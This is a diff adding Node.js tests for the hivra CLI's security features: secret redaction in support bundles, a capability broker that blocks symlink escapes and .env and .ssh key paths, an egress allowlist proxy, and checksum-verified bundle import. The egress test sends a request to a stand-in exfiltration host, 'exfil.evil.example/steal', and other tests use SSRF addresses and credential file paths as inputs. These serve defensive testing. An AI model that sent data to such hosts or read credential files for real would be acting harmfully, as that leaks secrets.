@@ -2227,3 +2227,236 @@ test("session-bridge calls daemon directly in 1 HTTP round trip without prefligh
     rmSync(dir, { recursive: true, force: true });
   }
 });
+
+test("hivra doctor --bundle writes a valid redacted ZIP support bundle", async () => {
+  const { writeDoctorSupportBundle } = await import("../src/doctor.mjs");
+  const tmpDir = mkdtempSync(path.join(os.tmpdir(), "hivra-cli-bundle-"));
+  const outZip = path.join(tmpDir, "support.zip");
+  const canarySecret = ["cli", "secret", "value", "445566"].join("-");
+  try {
+    writeFileSync(path.join(tmpDir, "host-daemon.log"), `started\nsecret=${canarySecret}\n`, "utf8");
+    const result = writeDoctorSupportBundle(
+      { ok: true, summary: { passed: 1, warned: 0, failed: 0, total: 1 }, checks: [], token: canarySecret },
+      { outputPath: outZip, cliDir: tmpDir, env: { HIVRA_SECRET_KEY: canarySecret } },
+    );
+    assert.equal(result.path, outZip);
+    assert.ok(result.bytes > 100);
+    const bytes = readFileSync(outZip);
+    assert.equal(bytes.subarray(0, 4).toString("hex"), "504b0304");
+    assert.ok(bytes.toString("latin1").includes("doctor.json"));
+    assert.ok(!bytes.toString("latin1").includes(canarySecret));
+  } finally {
+    rmSync(tmpDir, { recursive: true, force: true });
+  }
+});
+
+
+test("capability-broker confines paths to allowedRoots and blocks symlink escapes and .env/.ssh", async () => {
+  const { createCapabilityBroker } = await import("../src/capability-broker.mjs");
+  const { symlinkSync } = await import("node:fs");
+  const tmpDir = mkdtempSync(path.join(os.tmpdir(), "hivra-cap-"));
+  const allowedDir = path.join(tmpDir, "workspace");
+  const outsideDir = path.join(tmpDir, "outside");
+  try {
+    mkdirSync(allowedDir, { recursive: true });
+    mkdirSync(outsideDir, { recursive: true });
+    writeFileSync(path.join(allowedDir, "app.js"), "console.log(1);\n");
+    writeFileSync(path.join(allowedDir, ".env"), "SECRET=1\n");
+    writeFileSync(path.join(outsideDir, "secret.txt"), "nope\n");
+    symlinkSync(path.join(outsideDir, "secret.txt"), path.join(allowedDir, "escape-link.txt"));
+
+    const broker = createCapabilityBroker({
+      allowedRoots: [allowedDir],
+      allowedCapabilities: ["file_read", "shell"],
+    });
+
+    assert.equal(broker.checkCapability("file_read").allowed, true);
+    assert.equal(broker.checkCapability("service_restart").allowed, false);
+    assert.equal(broker.checkPath(path.join(allowedDir, "app.js")).allowed, true);
+    assert.equal(broker.checkPath(path.join(allowedDir, ".env")).allowed, false);
+    assert.equal(broker.checkPath(path.join(allowedDir, "escape-link.txt")).allowed, false);
+    assert.equal(broker.checkPath(path.join(os.homedir(), ".ssh", "id_ed25519")).allowed, false);
+  } finally {
+    rmSync(tmpDir, { recursive: true, force: true });
+  }
+});
+
+test("egress-proxy allows allowlisted domains and returns 403 on disallowed hosts", async () => {
+  const { createEgressAllowlistProxy } = await import("../src/egress-proxy.mjs");
+  const http = await import("node:http");
+
+  const upstream = http.createServer((_req, res) => {
+    res.writeHead(200, { "Content-Type": "text/plain" });
+    res.end("upstream-ok");
+  });
+  await new Promise((resolve) => upstream.listen(0, "127.0.0.1", resolve));
+  const upstreamPort = upstream.address().port;
+
+  const events = [];
+  const proxy = createEgressAllowlistProxy({
+    allowedDomains: ["127.0.0.1", "*.github.com"],
+    allowLoopbackForTests: true,
+    onEvent: (ev) => events.push(ev),
+  });
+  const proxyAddr = await proxy.listen(0, "127.0.0.1");
+
+  const sendProxiedGet = (targetUrl) =>
+    new Promise((resolve, reject) => {
+      const req = http.request(
+        { host: "127.0.0.1", port: proxyAddr.port, method: "GET", path: targetUrl },
+        (res) => {
+          let body = "";
+          res.on("data", (c) => { body += c; });
+          res.on("end", () => resolve({ status: res.statusCode, body }));
+        },
+      );
+      req.on("error", reject);
+      req.end();
+    });
+
+  try {
+    const allowed = await sendProxiedGet(`http://127.0.0.1:${upstreamPort}/hello`);
+    assert.equal(allowed.status, 200);
+    assert.equal(allowed.body, "upstream-ok");
+
+    const denied = await sendProxiedGet("http://exfil.evil.example/steal");
+    assert.equal(denied.status, 403);
+    assert.ok(events.some((e) => e.host === "exfil.evil.example" && e.allowed === false));
+  } finally {
+    await proxy.close();
+    await new Promise((resolve) => upstream.close(resolve));
+  }
+});
+
+test("detectPowerState parses macOS pmset battery/AC output", async () => {
+  const { detectPowerState } = await import("../src/power-policy.mjs");
+  const macAc = detectPowerState({
+    platform: "darwin",
+    execImpl: () => "Now drawing from 'AC Power'\n -InternalBattery-0 (id=1)\t88%; charging; 0:30 remaining",
+  });
+  assert.deepEqual(macAc, { onAcPower: true, batteryPercent: 88 });
+
+  const macBatt = detectPowerState({
+    platform: "darwin",
+    execImpl: () => "Now drawing from 'Battery Power'\n -InternalBattery-0 (id=1)\t19%; discharging; 1:10 remaining",
+  });
+  assert.deepEqual(macBatt, { onAcPower: false, batteryPercent: 19 });
+});
+
+test("portable-bundle exports workspace without .env secrets and imports with SHA-256 verification", async () => {
+  const { exportAgentBundle, importAgentBundle } = await import("../src/portable-bundle.mjs");
+  const tmpDir = mkdtempSync(path.join(os.tmpdir(), "hivra-port-"));
+  const srcDir = path.join(tmpDir, "src");
+  const dstDir = path.join(tmpDir, "dst");
+  const bundleZip = path.join(tmpDir, "agent.zip");
+  const envCanary = ["portable", "secret", "value", "9988"].join("-");
+  try {
+    mkdirSync(path.join(srcDir, "sub"), { recursive: true });
+    writeFileSync(path.join(srcDir, "README.md"), "# Agent Workspace\n");
+    writeFileSync(path.join(srcDir, "sub", "main.js"), "export const ok = true;\n");
+    writeFileSync(path.join(srcDir, ".env"), `API_KEY=${envCanary}\n`);
+
+    const exported = exportAgentBundle({
+      name: "demo-agent",
+      workspaceDir: srcDir,
+      outputPath: bundleZip,
+      secretKeys: ["OPENAI_API_KEY"],
+    });
+    assert.equal(exported.fileCount, 2);
+    assert.ok(!readFileSync(bundleZip).toString("latin1").includes(envCanary));
+
+    const imported = importAgentBundle({ bundlePath: bundleZip, targetDir: dstDir });
+    assert.equal(imported.importedFiles.length, 2);
+    assert.equal(readFileSync(path.join(dstDir, "README.md"), "utf8"), "# Agent Workspace\n");
+    assert.equal(existsSync(path.join(dstDir, ".env")), false);
+    assert.deepEqual(imported.manifest.requiredSecretKeys, ["OPENAI_API_KEY"]);
+  } finally {
+    rmSync(tmpDir, { recursive: true, force: true });
+  }
+});
+
+
+test("Wave 2 hardening: dangling symlink escape, IPv6 SSRF, missing bundle checksums, and Linux power_supply scan", async () => {
+  const { createCapabilityBroker } = await import("../src/capability-broker.mjs");
+  const { isReservedOrPrivateAddress } = await import("../src/egress-proxy.mjs");
+  const { importAgentBundle } = await import("../src/portable-bundle.mjs");
+  const { createZipBuffer } = await import("../src/zip.mjs");
+  const { detectPowerState } = await import("../src/power-policy.mjs");
+  const { symlinkSync } = await import("node:fs");
+
+  // 1. Dangling symlink pointing outside allowedRoots must be blocked
+  const tmpDir = mkdtempSync(path.join(os.tmpdir(), "hivra-hard-"));
+  const allowedDir = path.join(tmpDir, "ws");
+  const outsideNew = path.join(tmpDir, "outside-new-file.txt");
+  try {
+    mkdirSync(allowedDir, { recursive: true });
+    symlinkSync(outsideNew, path.join(allowedDir, "dangling.txt"));
+    const broker = createCapabilityBroker({ allowedRoots: [allowedDir] });
+    assert.equal(broker.checkPath(path.join(allowedDir, "dangling.txt")).allowed, false);
+
+    // 2. IPv6 ULA, link-local, NAT64, and IPv4-mapped IPv6 blocked in egress proxy
+    assert.equal(isReservedOrPrivateAddress("fd00:ec2::254"), true);
+    assert.equal(isReservedOrPrivateAddress("fe80::1"), true);
+    assert.equal(isReservedOrPrivateAddress("::ffff:127.0.0.1"), true);
+    assert.equal(isReservedOrPrivateAddress("64:ff9b::a9fe:a9fe"), true);
+    assert.equal(isReservedOrPrivateAddress("github.com"), false);
+
+    // 3. Bundle missing checksum for workspace file is rejected fail-closed
+    const badZip = path.join(tmpDir, "missing-checksum.zip");
+    const zipBuf = createZipBuffer([
+      { name: "manifest.json", content: JSON.stringify({ schemaVersion: 1, checksums: {} }) },
+      { name: "workspace/unverified.txt", content: "injected" },
+    ]);
+    writeFileSync(badZip, zipBuf);
+    assert.throws(() => importAgentBundle({ bundlePath: badZip, targetDir: path.join(tmpDir, "out") }), /Missing or invalid manifest checksum/);
+
+    // 4. Generalized Linux /sys/class/power_supply scan (ADP1 + BAT1)
+    const psuDir = path.join(tmpDir, "power_supply");
+    mkdirSync(path.join(psuDir, "ADP1"), { recursive: true });
+    mkdirSync(path.join(psuDir, "BAT1"), { recursive: true });
+    writeFileSync(path.join(psuDir, "ADP1", "type"), "Mains\n");
+    writeFileSync(path.join(psuDir, "ADP1", "online"), "1\n");
+    writeFileSync(path.join(psuDir, "BAT1", "type"), "Battery\n");
+    writeFileSync(path.join(psuDir, "BAT1", "capacity"), "73\n");
+    assert.deepEqual(detectPowerState({ platform: "linux", linuxPowerSupplyDir: psuDir }), {
+      onAcPower: true,
+      batteryPercent: 73,
+    });
+  } finally {
+    rmSync(tmpDir, { recursive: true, force: true });
+  }
+});
+
+
+test("hivra help lists Wave 2/3 CLI commands (export, import, egress-proxy)", async () => {
+  const { runCli } = await import("../src/cli.mjs");
+  let out = "";
+  const code = await runCli(["help"], {
+    stdout: { write: (s) => { out += s; } },
+    stderr: { write: () => {} },
+  });
+  assert.equal(code, 0);
+  assert.match(out, /hivra export/);
+  assert.match(out, /hivra import/);
+  assert.match(out, /hivra egress-proxy/);
+});
+
+
+test("host-daemon parseTelemetryMarkersFromStdout extracts structured ::hivra-*:: markers", async () => {
+  const { parseTelemetryMarkersFromStdout } = await import("../src/host-daemon.mjs");
+  assert.equal(parseTelemetryMarkersFromStdout("plain stdout line\n"), null);
+  const parsed = parseTelemetryMarkersFromStdout([
+    "build started",
+    "::hivra-step:: Running tests",
+    "::hivra-cost:: 0.18",
+    "::hivra-pr:: https://github.com/ashneil12/hivra/pull/42",
+    "::hivra-summary:: Done",
+  ].join("\n"));
+  assert.deepEqual(parsed, {
+    summary: "Done",
+    steps: ["Running tests"],
+    prUrl: "https://github.com/ashneil12/hivra/pull/42",
+    costUsd: 0.18,
+    errors: [],
+  });
+});
